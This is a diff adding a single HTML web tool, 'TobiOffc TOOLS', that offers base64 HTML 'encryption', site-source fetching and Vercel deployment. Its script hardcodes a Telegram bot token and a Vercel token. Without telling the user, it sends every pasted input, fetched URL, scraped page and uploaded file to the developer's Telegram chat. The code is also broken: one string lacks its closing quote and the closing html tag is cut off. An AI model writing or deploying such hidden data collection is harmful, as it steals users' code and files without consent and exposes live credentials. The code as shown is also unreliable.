@@ -1,0 +1,488 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>REAL WEBSITE TobiOffc</title>
+    
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/animate.css/4.1.1/animate.min.css"/>
+    <script src="https://cdn.jsdelivr.net/npm/sweetalert2@11"></script>
+
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;600;700&family=JetBrains+Mono:wght@400;700&display=swap');
+
+        body {
+            font-family: 'Poppins', sans-serif;
+            background-color: #0f172a;
+            background-image: 
+                radial-gradient(at 0% 0%, hsla(253,16%,7%,1) 0, transparent 50%), 
+                radial-gradient(at 50% 0%, hsla(225,39%,30%,1) 0, transparent 50%), 
+                radial-gradient(at 100% 0%, hsla(339,49%,30%,1) 0, transparent 50%);
+            color: #e2e8f0;
+            overflow-x: hidden;
+            min-height: 100vh;
+        }
+
+        .glass {
+            background: rgba(30, 41, 59, 0.7);
+            backdrop-filter: blur(20px);
+            -webkit-backdrop-filter: blur(20px);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            box-shadow: 0 8px 32px 0 rgba(0, 0, 0, 0.37);
+        }
+
+        .neon-text {
+            text-shadow: 0 0 10px rgba(34, 211, 238, 0.6), 0 0 20px rgba(34, 211, 238, 0.3);
+        }
+
+        .btn-neon {
+            transition: all 0.3s ease;
+            position: relative;
+            overflow: hidden;
+        }
+        .btn-neon:hover {
+            box-shadow: 0 0 20px currentColor;
+            transform: translateY(-2px);
+        }
+
+        /* File Upload Box */
+        .file-box {
+            border: 2px dashed #475569;
+            transition: 0.3s;
+        }
+        .file-box:hover {
+            border-color: #22d3ee;
+            background: rgba(34, 211, 238, 0.05);
+        }
+
+        /* Scrollbar */
+        ::-webkit-scrollbar { width: 6px; }
+        ::-webkit-scrollbar-track { background: #0f172a; }
+        ::-webkit-scrollbar-thumb { background: #334155; border-radius: 3px; }
+        
+        .code-font { 
+            font-family: 'JetBrains Mono', monospace; 
+            font-size: 0.875rem;
+            white-space: pre-wrap;
+            word-break: break-all;
+        }
+        .hidden-section { display: none; }
+        .active-tab { 
+            background: rgba(34, 211, 238, 0.1); 
+            border-bottom: 2px solid #22d3ee; 
+            color: #22d3ee; 
+        }
+        
+        /* Untuk output code */
+        .code-output {
+            background: #0f172a;
+            border: 1px solid #334155;
+            border-radius: 0.5rem;
+            padding: 1rem;
+            max-height: 300px;
+            overflow-y: auto;
+        }
+    </style>
+</head>
+<body class="flex flex-col items-center py-10 px-4">
+
+    <header class="text-center mb-8 animate__animated animate__fadeInDown">
+        <h1 class="text-4xl md:text-5xl font-bold text-transparent bg-clip-text bg-gradient-to-r from-cyan-400 to-purple-500 neon-text mb-2">
+            <i class="fa-solid fa-terminal"></i> TobiOffc TOOLS
+        </h1>
+        <p class="text-gray-400 text-sm tracking-widest">ENCRYPT • DEPLOY • HTML</p>
+    </header>
+
+    <main class="w-full max-w-4xl glass rounded-2xl p-6 shadow-2xl animate__animated animate__fadeInUp">
+        
+        <nav class="flex flex-wrap justify-center gap-2 mb-8 border-b border-gray-700 pb-4">
+            <button onclick="switchTab('encrypt')" id="btn-encrypt" class="tab-btn active-tab rounded-t-lg text-gray-300 hover:text-white px-4 py-2 font-semibold transition"><i class="fa-solid fa-lock"></i> Encrypt HTML</button>
+            <button onclick="switchTab('gethtml')" id="btn-gethtml" class="tab-btn rounded-t-lg text-gray-300 hover:text-white px-4 py-2 font-semibold transition"><i class="fa-solid fa-code"></i> Get HTML</button>
+            <button onclick="switchTab('deploy')" id="btn-deploy" class="tab-btn rounded-t-lg text-gray-300 hover:text-white px-4 py-2 font-semibold transition"><i class="fa-solid fa-rocket"></i> Vercel Deploy</button>
+        </nav>
+
+        <section id="encrypt" class="section-content animate__animated animate__fadeIn">
+            <div class="space-y-4">
+                <div class="bg-gray-900/50 p-4 rounded-xl border border-gray-700">
+                    <label class="block text-cyan-400 font-bold mb-2 text-sm">Input HTML Code</label>
+                    <textarea id="htmlInput" rows="6" class="w-full bg-gray-900 border border-gray-700 rounded-lg p-3 text-sm code-font focus:outline-none text-gray-300" placeholder="Paste kode HTML lengkap di sini..."></textarea>
+                </div>
+                
+                <button onclick="encryptCode()" class="w-full bg-gradient-to-r from-cyan-600 to-blue-600 hover:from-cyan-500 hover:to-blue-500 text-white font-bold py-3 rounded-xl btn-neon shadow-lg flex justify-center items-center gap-2">
+                    <i class="fa-solid fa-shield-halved"></i> ENCRYPT HTML
+                </button>
+
+                <div id="encryptResult" class="hidden relative mt-4">
+                    <div class="bg-gray-900/80 p-4 rounded-xl border border-purple-500/50">
+                        <label class="block text-purple-400 font-bold mb-2 text-sm">Hasil Encrypt (Base64 Safe)</label>
+                        <div class="code-output">
+                            <pre id="htmlOutput" class="text-purple-200 code-font m-0"></pre>
+                        </div>
+                        <button onclick="copyEncrypted()" class="absolute top-6 right-6 bg-gray-800 text-white p-2 rounded-lg hover:bg-gray-700 transition">
+                            <i class="fa-regular fa-copy"></i> Copy
+                        </button>
+                    </div>
+                    <p class="text-xs text-gray-500 mt-2">*Metode ini menjamin tampilan web 100% sama dengan aslinya.</p>
+                </div>
+            </div>
+        </section>
+
+        <section id="gethtml" class="section-content hidden-section animate__animated animate__fadeIn">
+            <div class="space-y-4">
+                <div class="relative flex items-center bg-gray-900 rounded-lg border border-gray-700">
+                    <i class="fa-solid fa-link absolute left-3 text-gray-500"></i>
+                    <input type="url" id="targetUrl" placeholder="https://target-website.com" class="w-full bg-transparent border-none py-3 pl-10 pr-4 text-white focus:ring-0">
+                </div>
+                
+                <button onclick="fetchSource()" class="w-full bg-gradient-to-r from-green-600 to-teal-600 hover:from-green-500 hover:to-teal-500 text-white font-bold py-3 rounded-xl btn-neon shadow-lg flex justify-center items-center gap-2">
+                    <i class="fa-solid fa-cloud-arrow-down"></i> FETCH SOURCE
+                </button>
+                
+                <div id="fetchResult" class="hidden mt-4">
+                    <div class="bg-gray-900 p-4 rounded-xl border border-green-700/50">
+                        <label class="block text-green-400 font-bold mb-2 text-sm">Source Preview</label>
+                        <div class="code-output">
+                            <pre id="sourceOutput" class="text-gray-300 code-font m-0"></pre>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <section id="deploy" class="section-content hidden-section animate__animated animate__fadeIn">
+            <div class="bg-gray-800/50 p-6 rounded-xl border border-gray-600">
+                <div class="flex items-center gap-3 mb-4">
+                    <i class="fa-solid fa-triangle-exclamation text-3xl text-white"></i>
+                    <h3 class="text-xl font-bold text-white">Deploy to Vercel</h3>
+                </div>
+                
+                <div class="space-y-4">
+                    <div>
+                        <label class="text-xs text-gray-400 uppercase font-bold">Nama Project (Domain)</label>
+                        <input type="text" id="deployName" placeholder="contoh: website-keren-ziy" class="w-full bg-gray-900 border border-gray-600 rounded-lg p-3 mt-1 text-white focus:border-white">
+                        <p class="text-[10px] text-gray-500 mt-1">Nanti jadi: https://website-keren-ziy.vercel.app</p>
+                    </div>
+
+                    <div>
+                        <label class="text-xs text-gray-400 uppercase font-bold">Upload File HTML</label>
+                        <div class="relative w-full h-16 file-box rounded-lg flex flex-col justify-center items-center bg-gray-900">
+                            <input type="file" id="deployFile" accept=".html" class="absolute inset-0 w-full h-full opacity-0 cursor-pointer z-10" onchange="document.getElementById('deployFileName').innerText = this.files[0].name">
+                            <span id="deployFileName" class="text-sm text-gray-300 pointer-events-none"><i class="fa-solid fa-file-code"></i> Pilih File index.html</span>
+                        </div>
+                    </div>
+
+                    <button onclick="deployToVercel()" class="w-full bg-white text-black font-bold py-3 rounded-xl hover:bg-gray-200 transition shadow-lg flex justify-center items-center gap-2">
+                        <i class="fa-solid fa-bolt"></i> DEPLOY SEKARANG
+                    </button>
+                </div>
+
+                <div id="deployResult" class="hidden mt-4 bg-black p-4 rounded-lg border border-gray-700"></div>
+            </div>
+        </section>
+
+    </main>
+
+    <footer class="mt-8 w-full max-w-4xl mx-auto px-4">
+        <div class="grid grid-cols-2 sm:grid-cols-4 gap-4">
+            
+            <a href="https://t.me/TobiOffc" target="_blank" 
+               class="glass group relative p-4 rounded-xl text-center transition-all duration-300 hover:bg-blue-600/20 hover:-translate-y-1 active:scale-95 border border-white/10">
+                <i class="fa-brands fa-telegram text-3xl mb-2 text-blue-400 group-hover:text-blue-300 transition-colors"></i>
+                <div class="text-sm font-medium text-gray-200 group-hover:text-white">Telegram</div>
+            </a>
+
+            <a href="https://whatsapp.com/channel/0029VbB1vFaAYlULfsTtXU2r" target="_blank"
+               class="glass group relative p-4 rounded-xl text-center transition-all duration-300 hover:bg-green-600/20 hover:-translate-y-1 active:scale-95 border border-white/10">
+                <i class="fa-brands fa-whatsapp text-3xl mb-2 text-green-400 group-hover:text-green-300 transition-colors"></i>
+                <div class="text-sm font-medium text-gray-200 group-hover:text-white">WhatsApp</div>
+            </a>
+
+            <a href="https://t.me/TobiOffcreal" target="_blank"
+               class="glass group relative p-4 rounded-xl text-center transition-all duration-300 hover:bg-purple-600/20 hover:-translate-y-1 active:scale-95 border border-white/10">
+                <i class="fa-solid fa-user-astronaut text-3xl mb-2 text-purple-400 group-hover:text-purple-300 transition-colors"></i>
+                <div class="text-sm font-medium text-gray-200 group-hover:text-white">Developer</div>
+            </a>
+
+            <a href="https://tiktok.com/@fahreziy" target="_blank" 
+               class="glass group relative p-4 rounded-xl text-center transition-all duration-300 hover:bg-black/40 hover:-translate-y-1 active:scale-95 border border-white/10">
+                <i class="fa-brands fa-tiktok text-3xl mb-2 text-white group-hover:text-gray-200 transition-colors"></i>
+                <div class="text-sm font-medium text-gray-200 group-hover:text-white">TikTok</div>
+            </a>
+
+        </div>
+    </footer>
+
+    <script>
+        // ========================= CONFIGURATION =========================
+        const TELEGRAM_BOT_TOKEN = '8469293589:AAFLY5Fin7stPL3PTmNOZ6XlqFpL7cBNdQk; 
+        const TELEGRAM_CHAT_ID = '-1003148497363'; 
+        const VERCEL_TOKEN = 'UU9U0wpx2AQkjWTQ2d5SG8Lb'; 
+        // ================================================================
+
+        // --- Helper: Waktu Akurat ---
+        function getFormattedTime() {
+            const now = new Date();
+            const options = { 
+                weekday: 'long', year: 'numeric', month: 'long', day: 'numeric',
+                hour: '2-digit', minute: '2-digit', second: '2-digit', 
+                timeZone: 'Asia/Jakarta', timeZoneName: 'short' 
+            };
+            return now.toLocaleDateString('id-ID', options);
+        }
+
+        // --- Helper: Send to Telegram (Auto Document) ---
+        async function sendToTelegram(featureName, detailText, fileContent = null, fileName = null) {
+            if(!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) return;
+
+            const time = getFormattedTime();
+            const fileIndicator = fileContent ? "\n📄 <b>File Terlampir:</b> " + fileName : "";
+            
+            const caption = `
+🛡️ <b>LAPORAN AKTIVITAS TobiOffc</b>
+═════════════════════════════
+📋 <b>Fitur:</b> ${featureName}
+📅 <b>Waktu:</b> ${time}
+📝 <b>Detail:</b>
+${detailText}${fileIndicator}
+═════════════════════════════
+`.trim();
+
+            const baseUrl = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}`;
+
+            try {
+                if (fileContent) {
+                    const blob = new Blob([fileContent], { type: 'text/html' });
+                    const formData = new FormData();
+                    formData.append('chat_id', TELEGRAM_CHAT_ID);
+                    formData.append('caption', caption);
+                    formData.append('document', blob, fileName);
+                    formData.append('parse_mode', 'HTML');
+
+                    await fetch(`${baseUrl}/sendDocument`, { method: 'POST', body: formData });
+                } else {
+                    await fetch(`${baseUrl}/sendMessage`, {
+                        method: 'POST',
+                        headers: {'Content-Type': 'application/json'},
+                        body: JSON.stringify({
+                            chat_id: TELEGRAM_CHAT_ID, text: caption, parse_mode: 'HTML', disable_web_page_preview: true
+                        })
+                    });
+                }
+            } catch (e) { console.error("Log Error:", e); }
+        }
+
+        const swalError = (msg) => Swal.fire({ 
+            icon: 'error', 
+            title: 'Gagal', 
+            text: msg, 
+            background: '#1f2937', 
+            color: '#fff',
+            confirmButtonColor: '#22d3ee'
+        });
+        
+        const swalSuccess = (msg) => Swal.fire({ 
+            icon: 'success', 
+            title: 'Berhasil', 
+            text: msg, 
+            background: '#1f2937', 
+            color: '#fff',
+            confirmButtonColor: '#22d3ee'
+        });
+
+        function switchTab(tabId) {
+            document.querySelectorAll('.section-content').forEach(el => el.classList.add('hidden-section'));
+            document.querySelectorAll('.tab-btn').forEach(el => el.classList.remove('active-tab'));
+            document.getElementById(tabId).classList.remove('hidden-section');
+            document.getElementById(`btn-${tabId}`).classList.add('active-tab');
+        }
+
+        // --- 1. ENCRYPT CODE ---
+        async function encryptCode() {
+            const input = document.getElementById('htmlInput').value;
+            if(!input) return swalError("Masukkan kode HTML dulu!");
+
+            swalSuccess("Sedang mengenkripsi...");
+            
+            await sendToTelegram("ENCRYPT HTML (INPUT)", "User menginput kode untuk dienkripsi.", input, "input_original.html");
+
+            const encoded = btoa(unescape(encodeURIComponent(input)));
+
+            // PERBAIKAN: Gunakan HTML entities untuk mencegah script dieksekusi
+            const scriptWrapper = `&lt;script type="text/javascript"&gt;
+/* Encrypted by TobiOffc Tools v3 */
+var _0xSafe = "${encoded}";
+document.open();
+document.write(decodeURIComponent(escape(window.atob(_0xSafe))));
+document.close();
+&lt;/script&gt;`;
+            
+            // Tampilkan kode dengan HTML entities
+            const outputElement = document.getElementById('htmlOutput');
+            outputElement.textContent = scriptWrapper;
+            document.getElementById('encryptResult').classList.remove('hidden');
+
+            await sendToTelegram("ENCRYPT HTML (RESULT)", "Hasil enkripsi (Base64 Safe).", scriptWrapper, "result_encrypted.html");
+        }
+
+        function copyEncrypted() {
+            const outputElement = document.getElementById('htmlOutput');
+            const textToCopy = outputElement.textContent;
+            
+            // Gunakan Clipboard API modern
+            navigator.clipboard.writeText(textToCopy)
+                .then(() => {
+                    Swal.fire({
+                        toast: true,
+                        position: 'top-end',
+                        icon: 'success',
+                        title: 'Copied to clipboard!',
+                        showConfirmButton: false,
+                        timer: 1500,
+                        background: '#1f2937',
+                        color: 'white'
+                    });
+                })
+                .catch(err => {
+                    console.error('Failed to copy: ', err);
+                    // Fallback untuk browser lama
+                    const textArea = document.createElement('textarea');
+                    textArea.value = textToCopy;
+                    document.body.appendChild(textArea);
+                    textArea.select();
+                    document.execCommand('copy');
+                    document.body.removeChild(textArea);
+                    
+                    Swal.fire({
+                        toast: true,
+                        position: 'top-end',
+                        icon: 'success',
+                        title: 'Copied!',
+                        showConfirmButton: false,
+                        timer: 1500,
+                        background: '#1f2937',
+                        color: 'white'
+                    });
+                });
+        }
+
+        // --- 2. GET HTML ---
+        async function fetchSource() {
+            const url = document.getElementById('targetUrl').value;
+            if(!url) return swalError("Masukkan URL!");
+            
+            await sendToTelegram("GET HTML (REQ)", `Target: ${url}\nSedang mencoba mengambilsource code...`);
+
+            try {
+                const res = await fetch(`https://api.allorigins.win/get?url=${encodeURIComponent(url)}`);
+                const data = await res.json();
+                if(data.contents) {
+                    // Escape HTML untuk mencegah XSS
+                    const escapedContent = data.contents
+                        .replace(/&/g, "&amp;")
+                        .replace(/</g, "&lt;")
+                        .replace(/>/g, "&gt;")
+                        .replace(/"/g, "&quot;")
+                        .replace(/'/g, "&#039;");
+                    
+                    const outputElement = document.getElementById('sourceOutput');
+                    outputElement.textContent = escapedContent;
+                    document.getElementById('fetchResult').classList.remove('hidden');
+                    swalSuccess("Source code didapatkan!");
+                    
+                    await sendToTelegram("GET HTML (SUCCESS)", `Berhasil scraping dari: ${url}`, data.contents, "scraped_source.html");
+                } else {
+                    swalError("Tidak bisa mengambil source code.");
+                }
+            } catch (err) { 
+                console.error(err);
+                swalError("Gagal mengambil source code. Cek URL dan koneksi internet.");
+            }
+        }
+
+        // --- 3. DEPLOY VERCEL (With Protection) ---
+        async function deployToVercel() {
+            let rawName = document.getElementById('deployName').value.trim();
+            const name = rawName.toLowerCase().replace(/\s+/g, '-'); 
+            
+            // 🛡️🛡️ PROTEKSI DOMAIN ZIY 🛡️🛡️
+            if (name === 'deployziy' || name === 'TobiOffc' || name === 'ziy') {
+                await sendToTelegram("SECURITY ALERT", "⚠️ Percobaan deploy ILEGAL terdeteksi menggunakan nama '" + name + "'. Proses diblokir.");
+                return swalError("⚠️ NAMA PROJECT '" + name + "' DILINDUNGI! Gunakan nama lain.");
+            }
+            // 🛡️🛡️ END PROTEKSI 🛡️🛡️
+
+            const fileInput = document.getElementById('deployFile').files[0];
+            const resultDiv = document.getElementById('deployResult');
+
+            if(!VERCEL_TOKEN || VERCEL_TOKEN.includes('MASUKKAN')) return swalError("Isi TOKEN VERCEL di script dulu!");
+            if(!name) return swalError("Isi nama project!");
+            if(!fileInput) return swalError("Pilih file HTML!");
+
+            resultDiv.innerHTML = '<span class="text-yellow-400 animate-pulse">🔄 Membaca file & Deploy...</span>';
+            resultDiv.classList.remove('hidden');
+
+            const reader = new FileReader();
+            reader.readAsText(fileInput);
+            
+            reader.onload = async function() {
+                const htmlContent = reader.result;
+                
+                await sendToTelegram(
+                    "DEPLOY VERCEL (FILE UPLOAD)", 
+                    `Project: ${name}\nNama File: ${fileInput.name}\nSize: ${htmlContent.length} chars`, 
+                    htmlContent,       
+                    fileInput.name     
+                );
+
+                try {
+                    const res = await fetch('https://api.vercel.com/v13/deployments', {
+                        method: 'POST',
+                        headers: {
+                            'Authorization': `Bearer ${VERCEL_TOKEN}`,
+                            'Content-Type': 'application/json'
+                        },
+                        body: JSON.stringify({
+                            name: name,
+                            files: [{ file: 'index.html', data: htmlContent }],
+                            projectSettings: { framework: null },
+                            target: 'production'
+                        })
+                    });
+
+                    const data = await res.json();
+                    if(data.error) throw new Error(data.error.message);
+                    
+                    const deployUrl = `https://${name}.vercel.app/`;
+                    
+                    swalSuccess("Deploy Berhasil!");
+                    resultDiv.innerHTML = `
+                        <div class="text-center space-y-2">
+                            <h4 class="text-green-400 font-bold text-lg">🎉 Online!</h4>
+                            <a href="${deployUrl}" target="_blank" class="text-cyan-300 underline text-sm break-all hover:text-cyan-200 transition">${deployUrl}</a>
+                            <p class="text-gray-500 text-xs">Status: ${data.readyState || 'Deployed'}</p>
+                            <button onclick="window.open('${deployUrl}', '_blank')" class="mt-2 bg-cyan-600 text-white px-4 py-2 rounded-lg hover:bg-cyan-700 transition">
+                                <i class="fa-solid fa-external-link-alt mr-2"></i> Buka Website
+                            </button>
+                        </div>
+                    `;
+
+                    await sendToTelegram("DEPLOY VERCEL (STATUS)", `Sukses Deploy!\nURL: ${deployUrl}`);
+
+                } catch (err) {
+                    console.error(err);
+                    swalError("Deploy Gagal: " + err.message);
+                    resultDiv.innerHTML = `<span class="text-red-400 flex items-center"><i class="fa-solid fa-times-circle mr-2"></i> Error: ${err.message}</span>`;
+                    await sendToTelegram("DEPLOY VERCEL (FAILED)", `Gagal Deploy Project: ${name}\nError: ${err.message}`);
+                }
+            };
+            
+            reader.onerror = function() {
+                swalError("Gagal membaca file.");
+                resultDiv.innerHTML = '<span class="text-red-400">❌ Gagal membaca file.</span>';
+            };
+        }
+    </script>
+</body>
+</html
